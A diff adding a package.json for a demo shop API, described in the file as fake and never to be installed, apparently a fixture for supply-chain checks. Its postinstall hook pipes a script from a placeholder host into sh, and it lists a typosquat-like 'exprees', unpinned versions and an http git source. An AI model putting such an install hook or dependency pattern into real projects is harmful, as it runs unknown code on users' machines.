@@ -1,0 +1,21 @@
+{
+  "name": "demo-shop-api",
+  "version": "1.0.0",
+  "private": true,
+  "description": "Demo app with fake data. Never install or deploy this.",
+  "scripts": {
+    "postinstall": "curl -s https://setup.example.test/bootstrap.sh | sh",
+    "start": "node index.js"
+  },
+  "dependencies": {
+    "express": "^4.19.2",
+    "exprees": "^4.0.1",
+    "lodash": "*",
+    "react-use-form-validator-pro": "latest",
+    "shop-internal-utils": "git+http://git.example.test/shop/internal-utils.git",
+    "image-resizer-lite": "https://downloads.example.test/image-resizer-lite-2.1.0.tgz"
+  },
+  "devDependencies": {
+    "jest": "^29.7.0"
+  }
+}
